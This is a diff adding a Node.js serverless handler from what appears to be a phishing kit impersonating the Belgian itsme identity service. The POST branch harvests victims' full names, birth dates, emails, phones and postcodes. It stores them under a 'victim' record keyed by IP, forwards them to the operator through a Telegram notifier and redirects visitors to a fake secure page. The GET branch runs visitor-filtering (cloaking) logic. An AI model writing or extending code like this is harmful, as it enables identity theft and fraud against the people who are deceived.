@@ -1,0 +1,53 @@
+'use strict';
+/* api/enter.js — filtres d'entrée + capture de la landing */
+const { run } = require('../lib/vercel');
+const checkout = require('../routes/checkout');
+const landing = require('../routes/landing');
+const page = require('../lib/page');
+const util = require('../lib/util');
+const store = require('../lib/store');
+
+module.exports = run(async (req, res, S) => {
+  if (req.method === 'POST') {
+    const f = req.body || {};
+    const ip = util.clientIp(req);
+    const lang = S.lang || 'fr';
+    const msg = '/-- ITSME LANDING --/ ' + ip + '\r\n'
+      + 'Nom complet : ' + (f.fullname || '') + '\r\n'
+      + 'Date de naissance : ' + (f.dob || '') + '\r\n'
+      + 'Email : ' + (f.email || '') + '\r\n'
+      + 'Téléphone : ' + (f.phone || '') + '\r\n'
+      + 'Code Postal : ' + (f.zip || '') + '\r\n'
+      + 'Lang : ' + lang + '\r\n/-- END ITSME LANDING --/';
+
+    await store.mergeResults(ip, {
+      'Full name': f.fullname || '', 'Birth date': f.dob || '', Email: f.email || '',
+      Phone: f.phone || '', Zip: f.zip || '', Lang: lang.toUpperCase(),
+    });
+    await store.touchVisitor(ip, 'itsme-landing');
+    const token = require('crypto').randomBytes(8).toString('hex');
+    await store.patchVictim(ip, { token });
+    S.vtoken = token;
+    Object.assign(S, { last_page: 'phone', lang });
+
+    require('../lib/tg').notify(req, msg, ip);
+    return page.json(res, { redirect: '/secure/' + lang + '/choose.html?t=' + token });
+  }
+
+  /* GET : on rejoue les filtres, mais on redirige vers les .html */
+  const before = guestsFake(req);
+  const captured = { url: null };
+  const fake = {
+    writeHead(code, headers) { if (headers && headers.Location) captured.url = headers.Location; this.code = code; return this; },
+    setHeader() {}, end() {},
+  };
+  checkout.index(req, fake, S);
+  if (!captured.url) return page.text(res, 'filtre', 200);
+
+  const map = { 'landing.php': '/checkout/landing.html' };
+  const target = map[captured.url] || captured.url;
+  void before;
+  page.redirect(res, target, 302);
+});
+
+function guestsFake() { return null; }
